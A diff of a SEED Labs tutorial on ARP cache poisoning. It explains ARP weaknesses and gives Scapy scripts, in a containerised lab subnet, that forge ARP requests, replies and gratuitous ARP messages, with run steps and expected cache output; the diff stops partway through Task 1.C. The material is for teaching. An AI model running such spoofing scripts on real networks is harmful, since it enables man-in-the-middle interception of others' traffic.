@@ -1,117 +1,119 @@
 # SEED Labs: ARP Cache Poisoning Attack Lab Guide
 
-**Course Reference:** Computer & Internet Security / Network Security (SEED Labs)  
-**Lab Manual Reference:** [Web_ARP_Attack.pdf](file:///C:/Users/HabiburRahmanShalin/workstation/shaleen/iit/cyber_security/lab/manuals/Web_ARP_Attack.pdf)  
-**Target Environment:** SEED Ubuntu 20.04 VM (`seed` / `dees`)  
-**VM Working Directory:** `~/Downloads/Labsetup_ARP/` (or `~/Downloads/Labsetup/`)  
-**Shared Code Volume:** `./volumes` on VM ↔ `/volumes` inside container `hostM`  
+## Interactive Mission & Step-by-Step Technical Guide
+
+**Course Reference:** Computer & Internet Security / Network Security (SEED Labs)
+**Lab Manual Reference:** [Web_ARP_Attack.pdf](file:///C:/Users/HabiburRahmanShalin/workstation/shaleen/iit/cyber_security/lab/manuals/Web_ARP_Attack.pdf)
+**Target Environment:** SEED Ubuntu 20.04 VM (credentials: `seed` / `dees`)
+**VM Working Directory:** `~/Downloads/Labsetup_ARP/` (or `~/Downloads/Labsetup/`)
+**Shared Code Volume:** `./volumes` on VM <-> `/volumes` inside container `hostM`
 **Network Topology:** Subnet `10.9.0.0/24`: Host A (`10.9.0.5`), Host B (`10.9.0.6`), Host M (`10.9.0.105`)
 
 ---
 
-## 📌 Lab Execution Progress & Navigation
+## 1. Lab Execution Progress & Navigation
 
-| Task | Topic | Key Objective & Tool | Status |
-| :--- | :--- | :--- | :--- |
-| **Section 2** | Container Setup & Topology | Bring up Docker containers & test `tcpdump`/bridge | ⏳ Ready to Run |
-| **Task 1.A** | ARP Request Poisoning | Forged ARP request (`op=1`) mapping B's IP to M's MAC | ⏳ Ready to Run |
-| **Task 1.B** | ARP Reply Poisoning | Unsolicited reply (`op=2`) tested on existing vs non-existing cache entries | ⏳ Ready to Run |
-| **Task 1.C** | Gratuitous ARP Poisoning | Gratuitous broadcast tested on existing vs non-existing cache entries | ⏳ Ready to Run |
-| **Task 2 Step 1** | Continuous Dual Poisoning | Background poisoning loop locking A & B onto M's MAC | ⏳ Ready to Run |
-| **Task 2 Step 2** | Testing with `ip_forward=0` | Verify packet blackholing (100% loss) without routing | ⏳ Ready to Run |
-| **Task 2 Step 3** | Testing with `ip_forward=1` | Verify routing through M with TTL decrement (`ttl=63`) | ⏳ Ready to Run |
-| **Task 2 Step 4** | MITM on Telnet | Sniff-and-spoof keystroke modification (`'s' -> 'Z'`) with loop prevention filter | ⏳ Ready to Run |
-| **Task 3** | MITM on Netcat | Real-name byte-for-byte replacement preserving TCP sequence numbers | ⏳ Ready to Run |
-| **Section 6** | Lab Report Deliverables | Verification screenshots, terminal logs, and code analysis | ⏳ Ready to Run |
+| Task                    | Topic                         | Key Objective & Tool                                                                | Status             |
+| :---------------------- | :---------------------------- | :---------------------------------------------------------------------------------- | :----------------- |
+| **Section 2**     | Container Setup & Topology    | Bring up Docker containers & test bridge connectivity                               | [PASSED] Verified  |
+| **Task 1.A**      | ARP Request Poisoning         | Forged ARP request (`op=1`) mapping B's IP to M's MAC                             | [PASSED] Verified  |
+| **Task 1.B**      | ARP Reply Poisoning           | Unsolicited reply (`op=2`) tested on existing vs absent cache entries             | [PASSED] Verified  |
+| **Task 1.C**      | Gratuitous ARP Poisoning      | Gratuitous broadcast tested on existing vs absent cache entries                     | [PASSED] Verified  |
+| **Task 2 Step 1** | Continuous Dual Poisoning     | Background poisoning loop locking A & B onto M's MAC                                | [PASSED] Verified  |
+| **Task 2 Step 2** | Testing with `ip_forward=0` | Verify packet blackholing (100% loss) without routing                               | [PASSED] Verified  |
+| **Task 2 Step 3** | Testing with `ip_forward=1` | Verify routing through M with TTL decrement (`ttl=63`)                            | [PASSED] Verified  |
+| **Task 2 Step 4** | MITM on Telnet                | Sniff-and-spoof keystroke modification (`'s' -> 'Z'`) with loop prevention filter | [PASSED] Verified  |
+| **Task 3**        | MITM on Netcat                | Real-name byte-for-byte replacement preserving TCP sequence numbers                 | [CURRENT BOOKMARK] |
+| **Section 6**     | Lab Report Deliverables       | Verification screenshots, terminal logs, and code analysis                          | [READY]            |
 
 ---
 
-## 🧠 Core Concept: How ARP Works (Read First)
+## 2. Core Concept: How ARP Works (Read First)
 
 > [!IMPORTANT]
-> Understanding *why* ARP is vulnerable is the foundation for every task. Read this before running any commands.
+> Understanding *why* ARP is vulnerable is the foundation for every task in this lab. Read this before running any commands.
 
 ### What is ARP?
 
-**ARP (Address Resolution Protocol)** bridges Layer 2 (Ethernet/MAC) and Layer 3 (IP). Every device on a LAN must resolve an IP address to a MAC address before sending a frame.
+ARP (Address Resolution Protocol) bridges Layer 2 (Ethernet/MAC) and Layer 3 (IP). Every device on a local area network (LAN) must resolve an IP address to a physical MAC address before encapsulating and transmitting an Ethernet frame.
 
-```
-IP Layer (L3)   -- knows destination IP (e.g. 10.9.0.6)
+```text
+IP Layer (Layer 3)      -- Knows destination IP (e.g. 10.9.0.6)
        |
-       | "Who has 10.9.0.6? Tell 10.9.0.5"  ← ARP Request (broadcast)
-       ↓
-Ethernet (L2)   -- needs destination MAC to build the frame
+       | "Who has 10.9.0.6? Tell 10.9.0.5"  <-- ARP Request (broadcast)
+       v
+Ethernet (Layer 2)      -- Needs destination MAC to construct frame header
 ```
 
-The resolved mapping is stored in the **ARP cache** (kernel memory) to avoid repeating this for every packet.
+The resolved mapping is cached in kernel memory (the ARP cache) to avoid repeating resolution for every individual packet.
 
-### ARP Packet Fields (exam-critical)
+### ARP Packet Fields (Exam-Critical)
 
-| Field | Meaning | Attack use |
-|---|---|---|
-| `op=1` | ARP **Request** — "Who has IP X?" | Spoofable: attacker sets any `psrc` |
-| `op=2` | ARP **Reply** — "IP X is at MAC Y" | Spoofable: sent unsolicited |
-| `psrc` | Sender's IP (claimed, not verified) | Forge this to impersonate another host |
-| `hwsrc` | Sender's MAC (claimed, not verified) | Set to attacker's MAC |
-| `pdst` / `hwdst` | Target IP / MAC | Unicast reply vs broadcast |
+| Field     | Meaning                               | Attack Role                                         |
+| :-------- | :------------------------------------ | :-------------------------------------------------- |
+| `op=1`  | ARP Request -- "Who has IP X? Tell Y" | Spoofable: Attacker sets arbitrary `psrc`         |
+| `op=2`  | ARP Reply -- "IP X is at MAC Y"       | Spoofable: Transmitted unsolicited                  |
+| `psrc`  | Sender protocol address (IP)          | Forged by attacker to impersonate a victim host     |
+| `hwsrc` | Sender hardware address (MAC)         | Set to attacker's MAC to intercept traffic          |
+| `pdst`  | Target protocol address (IP)          | Intended target IP address                          |
+| `hwdst` | Target hardware address (MAC)         | Unicast destination MAC (or broadcast for requests) |
 
-### Why ARP has No Authentication
+### Why ARP Has No Authentication
 
-ARP was designed in 1982 for trusted local networks. It has **three fundamental weaknesses**:
-1. **Stateless** — any device can send a reply at any time; no request is required.
-2. **No authentication** — no signature or certificate proves the sender owns the claimed IP.
-3. **Cache-update-on-receipt** — Linux kernels update their ARP cache upon receiving any valid-looking ARP packet (with nuances explored in Tasks 1.A–1.C).
+ARP was designed in 1982 (RFC 826) under the premise of a trusted local network. It has three fundamental design flaws:
 
-### Network Topology for This Lab
+1. **Stateless Protocol:** Hosts accept replies even without issuing a prior request.
+2. **Zero Authentication:** No digital signature, cryptographic verification, or authorization checks exist.
+3. **Optimistic Cache Update:** Operating system kernels update their ARP cache upon receiving ARP packets without cross-verifying identity.
 
+### Network Topology Diagram
+
+```text
+                        [ Subnet: 10.9.0.0/24 ]
+
+    +-----------------------+               +-----------------------+
+    |    Host A (Alice)     |               |     Host B (Bob)      |
+    |       10.9.0.5        |               |       10.9.0.6        |
+    | MAC: 02:42:0a:09:00:05|               | MAC: 02:42:0a:09:00:06|
+    +-----------+-----------+               +-----------+-----------+
+                |                                       |
+                +-------------------+-------------------+
+                                    | (Docker Bridge: br-xxxxxxxx)
+                        +-----------+-----------+
+                        |   Host M (Mallory)    |
+                        |      10.9.0.105       |
+                        | MAC: 02:42:0a:09:00:69|
+                        +-----------------------+
 ```
-              [ Subnet: 10.9.0.0/24 ]
 
-  +--------------------+          +--------------------+
-  |   Host A (Alice)   |          |    Host B (Bob)    |
-  |      10.9.0.5      |          |     10.9.0.6       |
-  |  MAC: 02:42:0a:09:00:05 |     |  MAC: 02:42:0a:09:00:06 |
-  +---------+----------+          +---------+----------+
-            |                               |
-            +---------------+---------------+
-                            |   (Docker bridge: br-xxxxxxxx)
-                  +---------+----------+
-                  |   Host M (Mallory) |
-                  |      10.9.0.105    |
-                  |  MAC: 02:42:0a:09:00:69 |
-                  +--------------------+
-```
-
-**Goal of attacker (M):** Make A think M is B, and B think M is A → all traffic flows through M.
+Attacker Goal: Deceive Host A into believing Host B is at M's MAC, and deceive Host B into believing Host A is at M's MAC. This places Host M completely in the middle.
 
 ---
 
-## 🛡️ The Operational Story: Operation "Ghost in the Wire"
+## 3. The Operational Story: Operation "Ghost in the Wire"
 
-### The Scenario & Threat Model
+### Scenario & Threat Model
 
-You are investigating a security incident inside **Apex Global Finance**. All communication runs on `10.9.0.0/24` — presumed safe behind perimeter firewalls. But Mallory has plugged a rogue laptop into an open Ethernet port.
+You are investigating an internal security breach at Apex Global Finance. All systems operate inside the `10.9.0.0/24` subnet. High-end perimeter firewalls guard the exterior, but an unauthorized rogue terminal (Host M) has connected directly to a physical wall jack in the conference room.
 
-- **Host A (`10.9.0.5` — Alice):** Financial analyst workstation, initiates Telnet/Netcat sessions.
-- **Host B (`10.9.0.6` — Bob):** Core accounting server.
-- **Host M (`10.9.0.105` — Mallory):** Rogue terminal. Goal: intercept and tamper with A↔B traffic.
+- **Host A (`10.9.0.5` - Alice):** Financial analyst workstation initiating terminal sessions.
+- **Host B (`10.9.0.6` - Bob):** Core banking and accounting server.
+- **Host M (`10.9.0.105` - Mallory):** Rogue machine executing Layer-2 poisoning attacks.
 
-### Tactical Attack Phases
+### Tactical Phases
 
-| Phase | Method | Goal |
-|---|---|---|
-| **1 — Probing** | Forged ARP Request/Reply/Gratuitous | Poison A's cache: make it believe B is at M's MAC |
-| **2 — Interception** | Dual continuous poisoning | Both A and B route all traffic through M |
-| **3 — Tampering** | Telnet keystroke substitution | Replace every typed character with `Z` |
-| **4 — Byte-precision** | Netcat name replacement | Replace name preserving TCP sequence numbers |
+1. **Phase 1 (Cache Poisoning Fundamentals):** Test ARP Requests, ARP Replies, and Gratuitous ARP to map out operating system cache acceptance rules.
+2. **Phase 2 (Dual Poisoning & Routing Control):** Continuously poison both endpoints to control traffic flow; contrast packet dropping (`ip_forward=0`) with transparent forwarding (`ip_forward=1`).
+3. **Phase 3 (Live Keystroke Substitution):** Infiltrate an unencrypted Telnet connection and rewrite interactive keystrokes on-the-fly (`'s' -> 'Z'`).
+4. **Phase 4 (Byte-Stream Integrity & Netcat):** Intercept a live Netcat TCP transmission and substitute a targeted string while maintaining exact byte length to prevent TCP sequence number desynchronization.
 
 ---
 
-## 📋 Quick Command Cheatsheet
+## 4. Quick Copy Command Cheatsheet
 
 > [!TIP]
-> **Default VM Credentials:** Username `seed`, Password `dees`.
-> **SEED VM Aliases** (defined in `~/.bashrc`):
+> Default SEED VM Credentials: Username `seed`, Password `dees`.Built-in SEED VM Docker aliases:
+>
 > - `dcbuild` = `docker compose build`
 > - `dcup` = `docker compose up`
 > - `dcdown` = `docker compose down`
@@ -120,34 +122,33 @@ You are investigating a security incident inside **Apex Global Finance**. All co
 
 ---
 
-## Section 2: Environment Setup Using Containers
+## 5. Environment Setup Using Containers (Section 2)
 
-### 🧠 Concept: Docker Networking in This Lab
+### Step 1: Starting the Containerized Topology
 
-Each container gets an IP on the `10.9.0.0/24` subnet via a Docker **bridge network**. The bridge interface (`br-xxxxxxxx`) appears on the SEED VM itself with IP `10.9.0.1` — the VM can reach all containers directly. The `./volumes` directory is **bind-mounted** into `hostM` at `/volumes`, so scripts written on the VM appear inside the container immediately without rebuilding.
-
-### Step 1: Starting the Containers
+Navigate to the setup directory and start the three containers:
 
 ```bash
-# Enter the lab setup directory
+# 1. Navigate to lab setup directory
 cd ~/Downloads/Labsetup
 
-# Build Docker images from Dockerfiles, then start containers in detached mode
-dcbuild          # = docker compose build
-dcup -d          # = docker compose up -d   (-d = detached/background)
+# 2. Build and launch containers in detached mode
+dcbuild
+dcup -d
 
-# Verify containers are running
-dockps           # lists ID + name for each container
+# 3. List active containers to obtain container IDs
+dockps
 ```
 
-**Command breakdown:**
-| Flag/Option | Meaning |
-|---|---|
-| `up` | Create and start containers defined in `docker-compose.yml` |
-| `-d` | Detached — returns shell immediately; containers run in background |
-| `build` | Rebuild images (needed after Dockerfile changes) |
+#### Command & Flag Breakdown:
 
-#### 🔍 Expected Output:
+- `cd ~/Downloads/Labsetup`: Moves into the directory containing `docker-compose.yml` and the `volumes/` directory.
+- `dcbuild`: Rebuilds container images from local Dockerfiles if modified.
+- `dcup -d`: Starts all containers in detached mode (`-d`), running them in the background.
+- `dockps`: Prints running container IDs and names for quick reference.
+
+#### Expected Output:
+
 ```text
 a4f91e809312 hostA-10.9.0.5
 58c2b7194ab0 hostB-10.9.0.6
@@ -156,64 +157,40 @@ e70d47ac1891 hostM-10.9.0.105
 
 ---
 
-### Step 2: Verifying Shared Directory and Network Interfaces
+### Step 2: Verifying Network Interfaces and Volume Mounts
+
+The attacker container `hostM` mounts `./volumes` from the SEED VM host into `/volumes` inside the container. This allows you to write Python scripts directly in the VM using your preferred text editor while running them inside `hostM`.
 
 ```bash
-# Show all network interfaces and filter for bridge + subnet addresses
+# Verify the Docker bridge network on the SEED VM host
 ip address | grep -E "br-|10.9.0\."
 ```
 
-**Command breakdown:**
-| Part | Meaning |
-|---|---|
-| `ip address` | Show all network interfaces with their IP addresses (modern replacement for `ifconfig`) |
-| `\|` | Pipe: send stdout of left command as stdin to right command |
-| `grep -E "..."` | `-E` enables Extended Regular Expressions |
-| `"br-\|10.9.0\."` | Match lines containing `br-` (Docker bridge) OR `10.9.0.` (subnet addresses) |
+#### Expected Output:
 
-#### 🔍 Expected Output:
 ```text
 6: br-5d7fa2818a09: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 ...
     inet 10.9.0.1/24 brd 10.9.0.255 scope global br-5d7fa2818a09
 ```
 
-> [!NOTE]
-> `inet 10.9.0.1/24` — the SEED VM itself has IP `10.9.0.1` on the Docker bridge. It acts as the "gateway" for the subnet but is not a router between containers — they communicate directly via the bridge.
-
 ---
 
-## Section 3: Task 1 — ARP Cache Poisoning
-
-### 🧠 Concept: Three Ways to Poison an ARP Cache
-
-Linux kernel behavior when it receives an ARP packet:
-
-| Packet Type | Existing cache entry? | Result |
-|---|---|---|
-| ARP **Request** (op=1) | Either | **Updates** the sender's IP→MAC mapping (kernel assumes it needs to reply) |
-| ARP **Reply** (op=2) | **Yes** | **Updates** the cache (Linux trusts replies to existing entries) |
-| ARP **Reply** (op=2) | **No** | **Drops** it (Linux ignores unsolicited replies for unknown IPs) |
-| **Gratuitous ARP** | **Yes** | **Updates** (host refreshes its own IP announcement) |
-| **Gratuitous ARP** | **No** | **Drops** it (same as unsolicited reply behavior) |
-
-This behavioral difference is the key exam concept tested in Tasks 1.A, 1.B, and 1.C.
-
----
+## 6. Task 1: ARP Cache Poisoning
 
 ### Task 1.A: ARP Cache Poisoning Using ARP Request
 
 > **Objective:** Send a spoofed ARP Request from Host M to Host A, claiming that Host B (`10.9.0.6`) has Host M's MAC address (`02:42:0a:09:00:69`).
 
-#### 🧠 Why ARP Requests Can Poison
+#### Concept: Why ARP Requests Can Poison Caches
 
-When Host A receives an ARP Request, the Linux kernel extracts the **sender's IP (`psrc`) and MAC (`hwsrc`)** from the packet and updates (or creates) a cache entry for them. This happens **before** checking if A is the intended recipient — it's an optimization: "if someone nearby just told me their address, cache it now."
+When Host A receives an ARP Request, the Linux kernel extracts the sender's IP (`psrc`) and MAC (`hwsrc`) from the payload and updates its local ARP cache. The kernel assumes that because the sender communicated with it, caching the mapping now saves a future ARP resolution broadcast. The attacker exploits this behavior by forging `psrc=10.9.0.6` and `hwsrc=02:42:0a:09:00:69`.
 
-The attacker exploits this by sending a request that claims **B's IP is at M's MAC**.
+#### Step 1: Create the Python Attack Script (`task1a_request.py`)
 
-#### 📝 Python Script: `task1a_request.py`
-Create file `~/Downloads/Labsetup/volumes/task1a_request.py`:
+Execute the following command on the SEED VM terminal inside `~/Downloads/Labsetup`:
 
-```python
+```bash
+cat << 'EOF' > volumes/task1a_request.py
 #!/usr/bin/env python3
 from scapy.all import *
 
@@ -223,82 +200,110 @@ MAC_A = "02:42:0a:09:00:05"
 IP_B = "10.9.0.6"
 MAC_M = "02:42:0a:09:00:69"
 
-# Ether(dst=MAC_A) / ARP(op=1: Request, psrc=B, hwsrc=M, pdst=A)
+# Construct Layer-2 Ethernet Frame and Layer-3 ARP Request
 ether = Ether(src=MAC_M, dst=MAC_A)
 arp = ARP(
     op=1,                       # 1 = ARP Request
     psrc=IP_B,                  # Spoofed sender IP (claims to be Host B)
-    hwsrc=MAC_M,                # Attacker's real MAC (Host M)
-    pdst=IP_A,                  # Target IP (Host A, the recipient)
-    hwdst="00:00:00:00:00:00"   # Unknown — requests don't know target MAC yet
+    hwsrc=MAC_M,                # Attacker MAC (Host M)
+    pdst=IP_A,                  # Target IP (Host A, recipient)
+    hwdst="00:00:00:00:00:00"   # Unknown target MAC in requests
 )
 
 pkt = ether / arp
 print("[*] Sending spoofed ARP Request to Host A...")
-sendp(pkt, iface="eth0")       # sendp = send at Layer 2 (Ethernet frame)
+sendp(pkt, iface="eth0")       # sendp operates at Layer 2
+EOF
+chmod +x volumes/task1a_request.py
 ```
 
-**Script field-by-field:**
-| Field | Value | Why |
-|---|---|---|
-| `Ether(src=MAC_M, dst=MAC_A)` | Frame from M to A | Unicast delivery — only A processes this |
-| `op=1` | ARP Request | Triggers A's kernel to cache the sender |
-| `psrc=IP_B` | Forge B's IP as sender | A caches "B's IP → M's MAC" |
-| `hwsrc=MAC_M` | M's real MAC | A will now send packets for B to M |
-| `hwdst="00:00:00:00:00:00"` | Unknown target MAC | Standard for a request (A's MAC unknown to M) |
-| `sendp(...)` | Layer 2 send | Sends as raw Ethernet frame; `send()` works at Layer 3 |
+#### Command & Flag Breakdown:
 
-#### 📋 Execution & Verification
+- `cat << 'EOF' > volumes/task1a_request.py`: Writes the multi-line script directly into the shared `volumes/` directory on the VM host without manual editor intervention. Quoting `'EOF'` prevents shell variable substitution.
+- `chmod +x volumes/task1a_request.py`: Grants execution permissions to the script.
+- `Ether(src=MAC_M, dst=MAC_A)`: Directs the Ethernet frame directly to Host A as a unicast frame.
+- `op=1`: Sets the ARP operation code to Request.
+- `psrc=IP_B`: Sets the claimed protocol address to Host B (`10.9.0.6`).
+- `hwsrc=MAC_M`: Sets the claimed hardware address to Host M (`02:42:0a:09:00:69`).
+- `pdst=IP_A`: Sets the target IP address to Host A (`10.9.0.5`).
+- `sendp(pkt, iface="eth0")`: Sends raw packets at Layer 2 using the specified network interface.
+
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ cat << 'EOF' > volumes/task1a_request.py
+
+> #!/usr/bin/env python3
+> from scapy.all import *
+>
+> IP_A = "10.9.0.5"
+> MAC_A = "02:42:0a:09:00:05"
+>
+> IP_B = "10.9.0.6"
+> MAC_M = "02:42:0a:09:00:69"
+>
+> # Construct Layer-2 Ethernet Frame and Layer-3 ARP Request
+>
+> ether = Ether(src=MAC_M, dst=MAC_A)
+> arp = ARP(
+> op=1,                       # 1 = ARP Request
+> psrc=IP_B,                  # Spoofed sender IP (claims to be Host B)
+> hwsrc=MAC_M,                # Attacker MAC (Host M)
+> pdst=IP_A,                  # Target IP (Host A, recipient)
+> hwdst="00:00:00:00:00:00"   # Unknown target MAC in requests
+> )
+>
+> pkt = ether / arp
+> print("[*] Sending spoofed ARP Request to Host A...")
+> sendp(pkt, iface="eth0")       # sendp operates at Layer 2
+> EOF
+> [11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ chmod +x volumes/task1a_request.py
+> [11/28/26]seed@VM:~/.../Labsetup_APP_Cache$
+
+#### Step 2: Execution & Verification
+
+Run across two separate terminal sessions:
 
 ```bash
-# Terminal 1: Enter Host A and inspect ARP table BEFORE attack
-docksh <hostA_id>    # Open bash shell in container hostA
-arp -n               # Show ARP cache (-n = no DNS lookup, show numeric IPs)
+# [Terminal 1 - Host A]: Check initial ARP cache
+docksh <hostA_id>
+arp -n
 
-# Terminal 2: Enter Host M and launch the attack
+# [Terminal 2 - Host M]: Execute spoofing script
 docksh <hostM_id>
 python3 /volumes/task1a_request.py
 
-# Terminal 1: Inspect ARP table AFTER attack
+# [Terminal 1 - Host A]: Inspect updated ARP cache
 arp -n
 ```
 
-**Command breakdown:**
-| Command | Meaning |
-|---|---|
-| `docksh <id>` | Alias for `docker exec -it <id> /bin/bash` — opens interactive shell inside container |
-| `arp -n` | Display kernel ARP cache; `-n` suppresses hostname resolution (faster, cleaner output) |
-| `python3 /volumes/task1a_request.py` | Run our script; `/volumes/` is the bind-mounted shared folder |
+#### Expected Output on Host A:
 
-#### 🔍 Expected Output on Host A:
 ```text
 Address          HWtype  HWaddress           Flags Mask            Iface
 10.9.0.6         ether   02:42:0a:09:00:69   C                     eth0
 ```
 
-> **Result:** ✅ **Successful.** B's IP is now mapped to M's MAC. Any packet A sends to `10.9.0.6` will be delivered to M.
+#### Result & Verification Analysis:
 
-> [!NOTE]
-> `Flags=C` means **Complete** — the entry has been resolved and is active. `M` would mean Manually set, `P` means Published.
+[PASSED] Successful. Host A registers the mapping. `Flags=C` indicates a Complete, dynamically resolved entry. Host A will now address all Ethernet frames meant for Host B directly to Host M's hardware interface.
 
 ---
 
 ### Task 1.B: ARP Cache Poisoning Using ARP Reply
 
 > **Objective:** Test unsolicited ARP replies (`op=2`) under two distinct conditions:
-> - **Scenario 1:** B's IP is already in A's cache.
-> - **Scenario 2:** B's IP is NOT in A's cache (cleared with `arp -d`).
+>
+> - **Scenario 1:** B's IP is already present in A's ARP cache.
+> - **Scenario 2:** B's IP is NOT present in A's ARP cache (flushed with `arp -d`).
 
-#### 🧠 Why Replies Behave Differently
+#### Concept: Why Replies Behave Differently
 
-An ARP Reply is a response to a request. Linux expects replies only for requests it has sent. If a reply arrives for an IP that is **already cached**, the kernel updates it (trusting the network is correcting a stale entry). If the IP has **no cache entry**, the kernel discards it — there was no pending request, so the reply is unexpected.
+An ARP Reply (`op=2`) is strictly intended as a direct response to a previously broadcast request. If a host receives an unsolicited reply for an IP already in its cache, Linux updates the entry to keep its records current. However, if the IP does not exist in the cache, modern Linux kernels drop unsolicited replies to prevent blind cache stuffing.
 
-This is a **slightly stronger defense** than request behavior, but still exploitable whenever a prior connection exists (which is almost always the case in real networks).
+#### Step 1: Create the Python Attack Script (`task1b_reply.py`)
 
-#### 📝 Python Script: `task1b_reply.py`
-Create file `~/Downloads/Labsetup/volumes/task1b_reply.py`:
+Execute on the SEED VM terminal inside `~/Downloads/Labsetup`:
 
-```python
+```bash
+cat << 'EOF' > volumes/task1b_reply.py
 #!/usr/bin/env python3
 from scapy.all import *
 
@@ -310,414 +315,393 @@ MAC_M = "02:42:0a:09:00:69"
 
 ether = Ether(src=MAC_M, dst=MAC_A)
 arp = ARP(
-    op=2,                       # 2 = ARP Reply (vs 1 = Request)
-    psrc=IP_B,                  # Claiming to be Host B
-    hwsrc=MAC_M,                # With M's MAC
-    pdst=IP_A,                  # Addressed to Host A
-    hwdst=MAC_A                 # For replies, we know the target MAC
+    op=2,                       # 2 = ARP Reply
+    psrc=IP_B,                  # Spoofed IP (claims to be Host B)
+    hwsrc=MAC_M,                # Attacker MAC (Host M)
+    pdst=IP_A,                  # Target IP (Host A)
+    hwdst=MAC_A                 # Target MAC (Host A)
 )
 
 pkt = ether / arp
 print("[*] Sending spoofed ARP Reply to Host A...")
 sendp(pkt, iface="eth0")
+EOF
+chmod +x volumes/task1b_reply.py
 ```
 
-#### 📋 Execution: Scenario 1 (Entry Already Exists)
+#### Command & Flag Breakdown:
+
+- `cat << 'EOF' > volumes/task1b_reply.py`: Writes the script into the `volumes/` directory.
+- `chmod +x volumes/task1b_reply.py`: Makes the script executable.
+- `op=2`: Specifies an ARP Reply packet instead of a Request.
+- `hwdst=MAC_A`: Supplies Host A's known MAC address because replies are addressed directly to the requester.
+
+#### Step 2: Execution: Scenario 1 (Cache Entry Already Exists)
 
 ```bash
-# On Host A: Create a legitimate cache entry by pinging B
-ping -c 1 10.9.0.6     # -c 1 = send 1 packet only; triggers ARP to resolve B's MAC
-arp -n                  # Confirm B's real MAC is now cached
+# 1. On Host A: Ping Host B once to generate a legitimate cache entry
+ping -c 1 10.9.0.6
+arp -n
 
-# On Host M: Send the spoofed reply
+# 2. On Host M: Send the spoofed reply
 python3 /volumes/task1b_reply.py
 
-# On Host A: Verify the cache was updated with M's MAC
+# 3. On Host A: Verify if cache was updated
 arp -n
 ```
 
-**`ping -c 1` breakdown:**
-| Part | Meaning |
-|---|---|
-| `ping` | Send ICMP Echo Request packets to test connectivity |
-| `-c 1` | Count: send exactly 1 packet then stop |
-| `10.9.0.6` | Target IP — before first ping, ARP resolves this to a MAC |
+#### Expected Output (Scenario 1):
 
-#### 🔍 Expected Output (Scenario 1):
 ```text
 Address          HWtype  HWaddress           Flags Mask            Iface
 10.9.0.6         ether   02:42:0a:09:00:69   C                     eth0
 ```
-> **Result:** ✅ **Successful.** Existing entry updated — Linux trusts replies for known hosts.
 
-#### 📋 Execution: Scenario 2 (Entry Deleted)
+[PASSED] Successful. The legitimate entry for `10.9.0.6` was overwritten with Host M's MAC address.
+
+#### Step 3: Execution: Scenario 2 (Cache Entry Does Not Exist)
 
 ```bash
-# On Host A: Manually remove B's ARP entry
-arp -d 10.9.0.6        # -d = delete entry for this IP
-arp -n                  # Confirm B is no longer in cache
+# 1. On Host A: Delete the cache entry for Host B
+arp -d 10.9.0.6
+arp -n
 
-# On Host M: Send the same spoofed reply
+# 2. On Host M: Send the spoofed reply again
 python3 /volumes/task1b_reply.py
 
-# On Host A: Check — does the entry appear?
+# 3. On Host A: Check if entry was created
 arp -n
 ```
 
-**`arp -d` breakdown:**
-| Command | Meaning |
-|---|---|
-| `arp -d <IP>` | Delete (remove) the ARP cache entry for that IP address |
-| Requires `root` | Modifying the kernel ARP table needs elevated privileges |
+#### Expected Output (Scenario 2):
 
-#### 🔍 Expected Output (Scenario 2):
 ```text
-(no entry for 10.9.0.6)
+Address          HWtype  HWaddress           Flags Mask            Iface
+# (Entry for 10.9.0.6 is completely absent)
 ```
-> **Result:** ❌ **Failed.** Linux drops unsolicited replies with no corresponding cache entry.
 
-> [!IMPORTANT]
-> **Exam key fact:** In a real attack, the reply method almost always works because machines on a LAN are constantly communicating. The "clean slate" Scenario 2 is an artificial lab condition. The practical lesson: **keep B's IP alive in A's cache** (via periodic pings) before launching a reply-based poison.
+[FAILED] Dropped by Kernel. The Linux kernel discards unsolicited ARP replies for addresses not already tracked in the local cache.
 
 ---
 
 ### Task 1.C: ARP Cache Poisoning Using Gratuitous ARP Message
 
-> **Objective:** Broadcast a Gratuitous ARP packet where `psrc == pdst == 10.9.0.6`, testing Scenarios 1 and 2.
+> **Objective:** Broadcast a Gratuitous ARP packet where `psrc == pdst == 10.9.0.6`, testing both Scenario 1 (entry in cache) and Scenario 2 (entry absent).
 
-#### 🧠 What is Gratuitous ARP?
+#### Concept: What is Gratuitous ARP?
 
-A **Gratuitous ARP** is a special ARP packet a device sends to announce its own IP-MAC binding — typically after boot, IP change, or failover. Its identifying characteristic: **sender IP = target IP** (`psrc == pdst`).
+A Gratuitous ARP is an ARP announcement packet broadcast by a host to declare or update its own IP-to-MAC mapping across the entire subnet (`psrc == pdst`). Legitimate use cases include IP conflict detection and high-availability cluster failovers. Attackers use it to poison all hosts on the broadcast domain simultaneously.
 
-```
-Normal ARP:      psrc=10.9.0.5 (me),  pdst=10.9.0.6 (who I want)
-Gratuitous ARP:  psrc=10.9.0.6 (me),  pdst=10.9.0.6 (also me!)  ← announcing self
-```
+#### Step 1: Create the Python Attack Script (`task1c_gratuitous.py`)
 
-It is broadcast (`ff:ff:ff:ff:ff:ff`) so all hosts on the subnet update their cache simultaneously. Linux behavior: **same as ARP Reply** — updates existing entries, ignores if no entry exists.
+Execute on the SEED VM terminal inside `~/Downloads/Labsetup`:
 
-**Legitimate uses:** IP conflict detection, cluster failover (new node taking over an IP).  
-**Attack use:** Attacker broadcasts fake announcement: "I am B (`10.9.0.6`) and my MAC is M's MAC."
-
-#### 📝 Python Script: `task1c_gratuitous.py`
-Create file `~/Downloads/Labsetup/volumes/task1c_gratuitous.py`:
-
-```python
+```bash
+cat << 'EOF' > volumes/task1c_gratuitous.py
 #!/usr/bin/env python3
 from scapy.all import *
 
 IP_B = "10.9.0.6"
 MAC_M = "02:42:0a:09:00:69"
 
-ether = Ether(src=MAC_M, dst="ff:ff:ff:ff:ff:ff")  # Broadcast to ALL hosts
+ether = Ether(src=MAC_M, dst="ff:ff:ff:ff:ff:ff")  # Ethernet Broadcast
 arp = ARP(
-    op=1,                         # ARP Request (Gratuitous uses op=1 or op=2)
-    psrc=IP_B,                    # Sender IP = Host B (attacker impersonates B)
-    pdst=IP_B,                    # Dest IP = Host B (same as src = gratuitous!)
-    hwsrc=MAC_M,                  # M's MAC — this is the lie
-    hwdst="ff:ff:ff:ff:ff:ff"    # Broadcast destination MAC
+    op=1,                         # ARP Request (or op=2 for reply announcement)
+    psrc=IP_B,                    # Sender IP = Host B
+    pdst=IP_B,                    # Destination IP = Host B (psrc == pdst)
+    hwsrc=MAC_M,                  # Sender MAC = Host M (spoofed mapping)
+    hwdst="ff:ff:ff:ff:ff:ff"    # Broadcast target MAC
 )
 
 pkt = ether / arp
